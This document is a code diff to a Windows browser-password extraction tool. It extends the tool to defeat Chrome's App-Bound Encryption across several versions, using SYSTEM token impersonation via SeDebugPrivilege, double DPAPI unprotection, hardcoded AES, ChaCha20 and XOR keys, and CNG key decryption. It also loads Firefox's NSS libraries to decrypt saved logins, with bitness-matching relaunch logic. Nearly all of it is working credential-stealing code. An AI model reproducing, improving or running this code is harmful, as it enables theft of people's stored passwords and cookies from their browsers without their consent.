@@ -34,12 +34,12 @@ Usage
 """
 
 import os, sys, gc, json, time, shutil, sqlite3, ctypes, ctypes.wintypes
-import tempfile, argparse
+import tempfile, argparse, subprocess
 from base64 import b64decode
 
 # -- dependency check ---------------------------------------------------------
 try:
-    from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+    from cryptography.hazmat.primitives.ciphers.aead import AESGCM, ChaCha20Poly1305
 except ImportError:
     sys.exit("[-] Missing dependency:  pip install cryptography")
 
@@ -80,6 +80,7 @@ except Exception:
 # Constants
 # =============================================================================
 PROCESS_QUERY_INFORMATION = 0x0400
+PROCESS_QUERY_LIMITED_INFORMATION = 0x1000
 TOKEN_QUERY               = 0x0008
 TOKEN_DUPLICATE           = 0x0002
 TOKEN_IMPERSONATE         = 0x0004
@@ -93,10 +94,40 @@ TH32CS_SNAPPROCESS        = 0x00000002
 SYSTEM_SID                = "S-1-5-18"
 TokenUser                 = 1
 
-XOR_KEY = bytes.fromhex(
+# Chrome App-Bound Encryption (v20) constants, selected by key-blob flag:
+#   flag 1  : Chrome 127-132  -> built-in AES-256-GCM key
+#   flag 2  : Chrome 133-136  -> built-in ChaCha20-Poly1305 key
+#   flag 3  : Chrome 137-156  -> CNG "Google Chromekey1" + XOR key
+#   flag 4  : Chrome 157+     -> CNG "Google Chromekey2" + XOR key
+#   flag 98 : Edge/derived    -> CNG "Google Chromekey1" + XOR key
+FLAG1_AES_KEY = bytes.fromhex(
+    "B31C6E241AC846728DA9C1FAC4936651"
+    "CFFB944D143AB816276BCC6DA0284787"
+)
+FLAG2_CHACHA_KEY = bytes.fromhex(
+    "E98F37D7F4E1FA433D19304DC2258042"
+    "090E2D1D7EEA7670D41F738D08729660"
+)
+XOR_KEY_FLAG3 = bytes.fromhex(
     "CCF8A1CEC56605B8517552BA1A2D061C"
     "03A29E90274FB2FCF59BA4B75C392390"
 )
+XOR_KEY_FLAG4 = bytes.fromhex(
+    "208A6DA7114A44E6B463114BD9DA397E"
+    "939ADEFEDBF4588117926B0F2C503158"
+)
+XOR_KEY = XOR_KEY_FLAG3   # backwards-compatible alias
+
+NCRYPT_KEY_BY_FLAG = {
+    3:  "Google Chromekey1",
+    4:  "Google Chromekey2",
+    98: "Google Chromekey1",
+}
+XOR_KEY_BY_FLAG = {
+    3:  XOR_KEY_FLAG3,
+    4:  XOR_KEY_FLAG4,
+    98: XOR_KEY_FLAG3,
+}
 
 # NCrypt key name for Chrome's App-Bound Encryption
 BROWSER_NCRYPT_KEYS: dict[str, list[str]] = {
@@ -115,9 +146,13 @@ CHROMIUM_PATHS: dict[str, dict[str, str]] = {
     },
 }
 
+_SYSDRIVE  = os.environ.get("SystemDrive", "C:")
+
 FIREFOX_INSTALL_CANDIDATES = [
     rf"{_PROGFILES}\Mozilla Firefox",
     rf"{_PROGFX86}\Mozilla Firefox",
+    rf"{_SYSDRIVE}\Program Files\Mozilla Firefox",
+    rf"{_SYSDRIVE}\Program Files (x86)\Mozilla Firefox",
     rf"{_LAPPDATA}\Mozilla Firefox",
 ]
 
@@ -378,6 +413,15 @@ def get_pid_by_name(exe_name: str) -> int:
     return 0
 
 
+def get_system_pid() -> int:
+    """Get a SYSTEM process PID, preferring non-PPL processes (services.exe, svchost.exe)."""
+    for cand in (b"services.exe", b"svchost.exe", b"winlogon.exe"):
+        pid = get_pid_by_name(cand.decode())
+        if pid:
+            return pid
+    return 0
+
+
 # =============================================================================
 # SYSTEM impersonation
 # =============================================================================
@@ -389,15 +433,15 @@ def invoke_impersonate() -> bool:
     _log("Enabling SeDebugPrivilege...")
     enable_privilege("SeDebugPrivilege")
 
-    winlogon_pid = get_pid_by_name("winlogon.exe")
+    winlogon_pid = get_system_pid()
     if not winlogon_pid:
-        print(C.err("winlogon.exe not found"))
+        print(C.err("No accessible SYSTEM process found"))
         return False
 
-    _log(f"winlogon.exe PID -> {winlogon_pid}")
+    _log(f"SYSTEM process PID -> {winlogon_pid}")
     proc_h = tok_h = dup_h = None
     try:
-        ph = kernel32.OpenProcess(PROCESS_QUERY_INFORMATION, False, winlogon_pid)
+        ph = kernel32.OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, False, winlogon_pid)
         if not ph:
             print(C.err(f"OpenProcess failed: {ctypes.get_last_error()}")); return False
         proc_h = ph
@@ -466,19 +510,26 @@ def _ncrypt_decrypt_with_key(input_data: bytes, key_name: str) -> bytes:
         if prov_h.value: ncryptdll.NCryptFreeObject(prov_h)
 
 
-def decrypt_with_ncrypt(input_data: bytes, browser: str = "chrome") -> bytes:
-    """Try browser-specific NCrypt key names in order, fallback to Chrome key."""
+def decrypt_with_ncrypt(input_data: bytes, browser: str = "chrome",
+                        key_name: str | None = None) -> bytes:
+    """Decrypt with the flag-specific CNG key, or try browser keys in order."""
+    if key_name:
+        _log(f"Trying NCrypt key: {key_name!r}")
+        result = _ncrypt_decrypt_with_key(input_data, key_name)
+        _log(f"NCrypt success with key: {key_name!r}")
+        return result
+
     key_names = BROWSER_NCRYPT_KEYS.get(browser.lower(), ["Google Chromekey1"])
     last_exc: Exception = RuntimeError("No NCrypt key names defined")
 
-    for key_name in key_names:
+    for name in key_names:
         try:
-            _log(f"Trying NCrypt key: {key_name!r}")
-            result = _ncrypt_decrypt_with_key(input_data, key_name)
-            _log(f"NCrypt success with key: {key_name!r}")
+            _log(f"Trying NCrypt key: {name!r}")
+            result = _ncrypt_decrypt_with_key(input_data, name)
+            _log(f"NCrypt success with key: {name!r}")
             return result
         except RuntimeError as exc:
-            _log(f"NCrypt key {key_name!r} failed: {exc}")
+            _log(f"NCrypt key {name!r} failed: {exc}")
             last_exc = exc
 
     raise last_exc
@@ -512,7 +563,7 @@ def parse_chrome_key_blob(blob: bytes) -> dict:
         result["Iv"]         = blob[off:off+12]; off += 12
         result["Ciphertext"] = blob[off:off+32]; off += 32
         result["Tag"]        = blob[off:off+16]
-    elif flag in (3, 98):   # 98 = 0x62 - seen on Microsoft Edge
+    elif flag in (3, 4, 98):   # 98 = 0x62 - seen on Microsoft Edge; 4 = newer Chrome v20 format
         result["EncryptedAesKey"] = blob[off:off+32]; off += 32
         result["Iv"]              = blob[off:off+12]; off += 12
         result["Ciphertext"]      = blob[off:off+32]; off += 32
@@ -522,13 +573,39 @@ def parse_chrome_key_blob(blob: bytes) -> dict:
     return result
 
 def decrypt_chrome_key_blob(parsed: dict, browser: str = "chrome") -> bytes:
-    if parsed["Flag"] not in (3, 98):
-        raise NotImplementedError(f"Blob flag {parsed['Flag']} not supported")
+    flag = parsed["Flag"]
+
+    if flag == 1:
+        # Chrome 127-132: built-in AES-256-GCM key
+        _log("Decrypting key blob with built-in AES key (flag 1)")
+        return aes_gcm_decrypt(
+            FLAG1_AES_KEY, parsed["Iv"], parsed["Ciphertext"], parsed["Tag"]
+        )
+
+    if flag == 2:
+        # Chrome 133-136: built-in ChaCha20-Poly1305 key
+        _log("Decrypting key blob with built-in ChaCha20 key (flag 2)")
+        return ChaCha20Poly1305(FLAG2_CHACHA_KEY).decrypt(
+            parsed["Iv"], parsed["Ciphertext"] + parsed["Tag"], None
+        )
+
+    if flag not in (3, 4, 98):
+        raise NotImplementedError(f"Blob flag {flag} not supported")
+
+    # flag 3  (Chrome 137-156) -> Google Chromekey1 + XOR_KEY_FLAG3
+    # flag 4  (Chrome 157+)     -> Google Chromekey2 + XOR_KEY_FLAG4
+    # flag 98 (Edge/derived)    -> Google Chromekey1 + XOR_KEY_FLAG3
+    key_name = NCRYPT_KEY_BY_FLAG[flag]
+    xor_key  = XOR_KEY_BY_FLAG[flag]
+
     if not invoke_impersonate():
         raise PermissionError("Could not impersonate SYSTEM for NCryptDecrypt")
     try:
-        raw_aes   = decrypt_with_ncrypt(parsed["EncryptedAesKey"], browser)
-        final_aes = xor_bytes(raw_aes, XOR_KEY)
+        _log(f"NCrypt decrypt using {key_name!r} (flag {flag})")
+        raw_aes   = decrypt_with_ncrypt(
+            parsed["EncryptedAesKey"], browser, key_name=key_name
+        )
+        final_aes = xor_bytes(raw_aes, xor_key)
         return aes_gcm_decrypt(final_aes, parsed["Iv"], parsed["Ciphertext"], parsed["Tag"])
     finally:
         advapi32.RevertToSelf()
@@ -554,19 +631,26 @@ def get_master_key_v20(local_state_path: str, browser: str = "chrome") -> bytes:
     app_enc = b64decode(ls["os_crypt"]["app_bound_encrypted_key"])
     if app_enc[:4] != b"APPB":
         raise ValueError(f"Expected APPB header, got: {app_enc[:4]!r}")
+
+    # Round 1: SYSTEM DPAPI
     if not invoke_impersonate():
-        raise PermissionError("Failed to impersonate SYSTEM (round 1)")
+        raise PermissionError("Failed to impersonate SYSTEM")
     try:
         first = dpapi_unprotect(app_enc[4:])
         _log(f"Round-1 output: {len(first)} bytes")
     finally:
         advapi32.RevertToSelf()
-        _log("RevertToSelf after round 1")
+        _log("RevertToSelf after DPAPI round 1")
+
+    # Round 2: current-user DPAPI
     second = dpapi_unprotect(first)
     _log(f"Round-2 output: {len(second)} bytes")
+
     parsed = parse_chrome_key_blob(second)
     _log(f"Key blob flag: {parsed['Flag']}")
-    return decrypt_chrome_key_blob(parsed, browser)
+    mk = decrypt_chrome_key_blob(parsed, browser)
+    _log("Master key decrypted")
+    return mk
 
 
 # =============================================================================
@@ -664,12 +748,18 @@ class SECItem(ctypes.Structure):
 # =============================================================================
 # Firefox install + profile discovery
 # =============================================================================
-def get_firefox_install_path() -> str:
+def get_firefox_install_path() -> tuple[str, int]:
+    """Returns (path, bitness) of Firefox install. bitness: 32 or 64."""
     for path in FIREFOX_INSTALL_CANDIDATES:
-        if os.path.isfile(os.path.join(path, "nss3.dll")):
-            _log(f"Firefox install found: {path}")
-            return path
-    return ""
+        nss3 = os.path.join(path, "nss3.dll")
+        if os.path.isfile(nss3):
+            # Detect Firefox bitness from firefox.exe, falling back to nss3.dll
+            # (the DLL that actually has to match the host process).
+            ff_exe = os.path.join(path, "firefox.exe")
+            ff_bits = _pe_bits(ff_exe) or _pe_bits(nss3) or get_python_bitness()
+            _log(f"Firefox install found: {path} ({ff_bits}-bit)")
+            return path, ff_bits
+    return "", 0
 
 def get_firefox_profiles() -> list[str]:
     if not os.path.isdir(FIREFOX_PROFILES_DIR):
@@ -691,6 +781,18 @@ def load_nss(firefox_path: str) -> ctypes.CDLL:
         os.add_dll_directory(firefox_path)
     except (AttributeError, OSError):
         os.environ["PATH"] = firefox_path + ";" + os.environ.get("PATH", "")
+
+    # Load all NSS dependency DLLs first
+    nss_deps = ["mozglue.dll", "nspr4.dll", "plc4.dll", "plds4.dll",
+                "nss3.dll", "nssckbi.dll", "softokn3.dll"]
+    for dll in nss_deps:
+        dll_path = os.path.join(firefox_path, dll)
+        if os.path.isfile(dll_path):
+            try:
+                ctypes.CDLL(dll_path)
+                _log(f"Loaded {dll}")
+            except Exception as e:
+                _log(f"Could not load {dll}: {e}")
 
     nss3 = ctypes.CDLL(os.path.join(firefox_path, "nss3.dll"))
 
@@ -774,16 +876,169 @@ def extract_firefox_passwords(profile: str, nss3: ctypes.CDLL, pname: str) -> li
 
 
 # =============================================================================
+# Python bitness helpers (32-bit option / auto-relaunch)
+# =============================================================================
+def get_python_bitness() -> int:
+    return 64 if ctypes.sizeof(ctypes.c_void_p) == 8 else 32
+
+
+def _pe_bits(path: str) -> int | None:
+    """Return 32 or 64 from a PE executable header, or None if unreadable."""
+    try:
+        with open(path, "rb") as f:
+            data = f.read(4096)
+        if len(data) < 0x40:
+            return None
+        lfanew = int.from_bytes(data[0x3C:0x40], "little")
+        if lfanew <= 0 or lfanew + 6 > len(data):
+            return None
+        machine = int.from_bytes(data[lfanew + 4:lfanew + 6], "little")
+        if machine == 0x8664:
+            return 64
+        if machine == 0x14C:
+            return 32
+    except Exception:
+        pass
+    return None
+
+
+def find_python_for_bits(bits: int) -> str | None:
+    """Find a python.exe of the requested bitness on Windows."""
+    candidates: list[str] = []
+    win = os.environ.get("WINDIR", r"C:\Windows")
+
+    # Direct well-known paths
+    if bits == 32:
+        candidates.append(os.path.join(win, "SysWOW64", "python.exe"))
+        bases = [os.environ.get("ProgramFiles(x86)"), os.environ.get("ProgramFiles")]
+    else:
+        candidates.append(os.path.join(win, "Sysnative", "python.exe"))
+        candidates.append(os.path.join(win, "System32", "python.exe"))
+        bases = [os.environ.get("ProgramFiles"), os.environ.get("ProgramFiles(x86)")]
+
+    for base in bases:
+        if not base:
+            continue
+        try:
+            for name in os.listdir(base):
+                if name.lower().startswith("python"):
+                    exe = os.path.join(base, name, "python.exe")
+                    if os.path.isfile(exe):
+                        candidates.append(exe)
+        except OSError:
+            pass
+
+    local = os.environ.get("LOCALAPPDATA")
+    if local:
+        pyroot = os.path.join(local, "Programs", "Python")
+        if os.path.isdir(pyroot):
+            try:
+                for name in os.listdir(pyroot):
+                    exe = os.path.join(pyroot, name, "python.exe")
+                    if os.path.isfile(exe):
+                        candidates.append(exe)
+            except OSError:
+                pass
+
+    # Registry (covers installs not in standard folders)
+    try:
+        import winreg
+        view = winreg.KEY_WOW64_32KEY if bits == 32 else winreg.KEY_WOW64_64KEY
+        for root in (winreg.HKEY_LOCAL_MACHINE, winreg.HKEY_CURRENT_USER):
+            try:
+                with winreg.OpenKey(root, r"SOFTWARE\Python\PythonCore", 0,
+                                    winreg.KEY_READ | view) as k:
+                    i = 0
+                    while True:
+                        try:
+                            ver = winreg.EnumKey(k, i)
+                        except OSError:
+                            break
+                        i += 1
+                        try:
+                            with winreg.OpenKey(k, ver + r"\InstallPath") as ik:
+                                path, _ = winreg.QueryValueEx(ik, "")
+                                exe = os.path.join(path, "python.exe")
+                                if os.path.isfile(exe):
+                                    candidates.append(exe)
+                        except OSError:
+                            pass
+            except OSError:
+                pass
+    except ImportError:
+        pass
+
+    seen: set[str] = set()
+    for exe in candidates:
+        key = exe.lower()
+        if key in seen:
+            continue
+        seen.add(key)
+        if os.path.isfile(exe) and _pe_bits(exe) == bits:
+            return exe
+    return None
+
+
+def relaunch_with_python_bits(bits: int) -> None:
+    """Re-exec this script with a Python of the requested bitness.
+
+    On success the current process exits with the child's exit code.
+    """
+    cur = get_python_bitness()
+    if cur == bits:
+        return
+    guard = f"CXW_PY_RELAUNCHED_{bits}"
+    if os.environ.get(guard) == "1":
+        print(C.warn(f"Already relaunched for {bits}-bit Python; continuing as {cur}-bit."))
+        return
+
+    exe = find_python_for_bits(bits)
+    if not exe:
+        print(C.warn(
+            f"No {bits}-bit Python found; continuing with {cur}-bit Python.\n"
+            f"  Install a {bits}-bit Python or run the PowerShell script with -Use32Bit."
+        ))
+        return
+
+    env = dict(os.environ)
+    env[guard] = "1"
+    child_args = [a for a in sys.argv[1:] if a.lower() != "-use32bit"]
+    cmd = [exe, os.path.abspath(__file__), *child_args]
+    print(C.info(f"Relaunching with {bits}-bit Python: {exe}"))
+    try:
+        rc = subprocess.call(cmd, env=env)
+    except Exception as exc:
+        print(C.warn(f"Relaunch with {bits}-bit Python failed: {exc}"))
+        return
+    sys.exit(rc)
+
+
+# =============================================================================
 # Firefox main runner
 # =============================================================================
 def run_firefox(output: str | None) -> None:
-    firefox_path = get_firefox_install_path()
+    firefox_path, ff_bits = get_firefox_install_path()
     if not firefox_path:
         print(C.err(
             "nss3.dll not found. Firefox must be installed.\n"
             f"  Checked: {', '.join(FIREFOX_INSTALL_CANDIDATES)}"
         ))
         return
+
+    # Architecture check
+    ps_bits = get_python_bitness()
+    if ps_bits != ff_bits:
+        print(C.warn(
+            f"Architecture mismatch: Python is {ps_bits}-bit, Firefox is {ff_bits}-bit."
+        ))
+        if ff_bits in (32, 64):
+            print(C.warn(f"Relaunching with matching {ff_bits}-bit Python..."))
+            relaunch_with_python_bits(ff_bits)
+        print(C.warn(
+            f"NSS decryption may fail. Use matching bitness Python (e.g. "
+            f"{'C:\\Windows\\SysWOW64' if ff_bits == 32 else 'C:\\Windows\\System32'}"
+            f"\\python.exe for {ff_bits}-bit)."
+        ))
 
     profiles = get_firefox_profiles()
     if not profiles:
@@ -901,7 +1156,11 @@ def chrome_xtract(
     verbose:     bool       = False,
     hide_banner: bool       = False,
     output:      str | None = None,
+    use32bit:    bool       = False,
 ) -> None:
+
+    if use32bit:
+        relaunch_with_python_bits(32)
 
     global _V
     _V = verbose
@@ -1004,6 +1263,11 @@ examples:
     )
     parser.add_argument("-Verbose",    action="store_true", help="Enable verbose / debug output")
     parser.add_argument("-HideBanner", action="store_true", help="Suppress the ASCII banner")
+    parser.add_argument("-NoElevate",  action="store_true", help="Skip UAC elevation (WinRM/SSH)")
+    parser.add_argument(
+        "-Use32Bit", action="store_true",
+        help="Relaunch with 32-bit Python if available (useful for 32-bit Firefox/NSS)",
+    )
     parser.add_argument(
         "-Output",
         metavar="FILE",
@@ -1016,4 +1280,5 @@ examples:
         verbose     = args.Verbose,
         hide_banner = args.HideBanner,
         output      = args.Output,
+        use32bit    = args.Use32Bit,
     )
